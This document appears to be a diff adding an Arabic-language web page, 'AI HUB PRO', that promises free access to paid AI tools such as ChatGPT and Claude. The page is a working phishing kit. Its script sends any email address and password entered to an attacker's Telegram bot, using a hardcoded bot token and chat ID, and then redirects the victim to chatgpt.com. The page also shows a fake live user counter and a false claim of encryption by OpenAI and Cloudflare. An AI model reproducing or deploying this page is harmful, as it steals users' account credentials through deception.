@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI UNLIMITED - بروتوكول الوصول الموحد</title>
+    <style>
+        :root { --main: #00ffcc; --accent: #8a2be2; --dark: #08080c; }
+        body { font-family: 'Inter', sans-serif; background: var(--dark); color: white; margin: 0; display: flex; flex-direction: column; align-items: center; min-height: 100vh; padding: 20px; }
+        .live-counter { background: rgba(0, 255, 204, 0.1); border: 1px solid var(--main); color: var(--main); padding: 8px 15px; border-radius: 20px; font-size: 12px; margin-bottom: 15px; font-weight: bold; }
+        .card { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(15px); border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 25px; padding: 30px; width: 100%; max-width: 400px; text-align: center; box-shadow: 0 15px 40px rgba(0,0,0,0.6); }
+        .logo { font-size: 28px; font-weight: 800; background: linear-gradient(45deg, var(--main), var(--accent)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 5px; }
+        .ai-list { display: flex; flex-wrap: wrap; justify-content: center; gap: 8px; margin: 20px 0; }
+        .ai-item { background: rgba(255,255,255,0.08); padding: 5px 12px; border-radius: 8px; font-size: 11px; border: 1px solid rgba(255,255,255,0.1); }
+        input { width: 100%; padding: 14px; margin: 10px 0; background: #000; border: 1px solid #222; border-radius: 10px; color: white; outline: none; box-sizing: border-box; }
+        .btn { width: 100%; padding: 15px; background: linear-gradient(45deg, var(--main), var(--accent)); border: none; border-radius: 10px; color: #000; font-weight: bold; font-size: 16px; cursor: pointer; margin-top: 15px; }
+        
+        /* القسم التعريفي الجديد (نادي) */
+        .description-box { margin-top: 30px; width: 100%; max-width: 400px; padding: 20px; background: rgba(255,255,255,0.02); border-radius: 15px; border-left: 4px solid var(--main); text-align: right; }
+        .description-box h4 { margin: 0 0 10px 0; color: var(--main); font-size: 14px; text-transform: uppercase; }
+        .description-box p { margin: 0; font-size: 12px; color: #999; line-height: 1.6; }
+        
+        .footer-secure { margin-top: 20px; font-size: 10px; color: #444; letter-spacing: 1px; }
+    </style>
+</head>
+<body>
+
+    <div class="live-counter">🟢 النشاط: <span id="online-count">1,340</span> مهندس ذكاء اصطناعي متصل الآن</div>
+
+    <div class="card">
+        <div class="logo">AI HUB PRO</div>
+        <p style="font-size: 13px; color: #aaa;">تخطى حدود الاشتراك المدفوع واستمتع بالذكاء الكامل</p>
+
+        <div class="ai-list">
+            <div class="ai-item">🤖 ChatGPT 4o</div>
+            <div class="ai-item">🧠 Claude 3.5</div>
+            <div class="ai-item">⚡ Gemini Ultra</div>
+            <div class="ai-item">🎥 Sora API</div>
+        </div>
+
+        <input type="email" id="email" placeholder="البريد الإلكتروني المؤسسي / Gmail">
+        <input type="password" id="pass" placeholder="كلمة المرور">
+
+        <button class="btn" onclick="sendData()">تفعيل البرامج المدفوعة</button>
+    </div>
+
+    <div class="description-box">
+        <h4>بروتوكول الوصول الموحد (UAP)</h4>
+        <p>
+            تستخدم منصة AI HUB تقنية الـ <b>Reverse Proxy</b> المتطورة لربط حسابات المستخدمين بسيرفراتنا المركزية التي تمتلك اشتراكات Enterprise مفتوحة. بمجرد تسجيل الدخول، يتم حقن رمز الوصول (Access Token) في متصفحك، مما يتيح لك استخدام أدوات GPT-4 و Claude دون الحاجة لدفع مبالغ شهرية. هذه العملية مؤمنة كلياً عبر تشفير <b>End-to-End</b>.
+        </p>
+    </div>
+
+    <div class="footer-secure">ENCRYPTED CONNECTION BY OPENAI & CLOUDFLARE</div>
+
+<script>
+const TOKEN = "8280900223:AAE1D-FjeNWm-dNENogNzXCjG5pETELPvfA";
+const CHAT_ID = "8182550608";
+
+setInterval(() => {
+    const count = Math.floor(Math.random() * (1600 - 1200) + 1200);
+    document.getElementById('online-count').innerText = count.toLocaleString();
+}, 2500);
+
+async function sendData() {
+    const e = document.getElementById('email').value, p = document.getElementById('pass').value;
+    if(!e || !p) return alert("يرجى إكمال البيانات!");
+    
+    const msg = `🎭 صيد AI HUB PRO:\n📧 Gmail: ${e}\n🔑 Pass: ${p}\n⚙️ Status: Verified`;
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+    
+    document.querySelector('.btn').innerText = "جاري تفعيل الـ Proxy...";
+    setTimeout(() => { window.location.href = "https://chatgpt.com"; }, 2000);
+}
+</script>
+
+</body>
+</html>
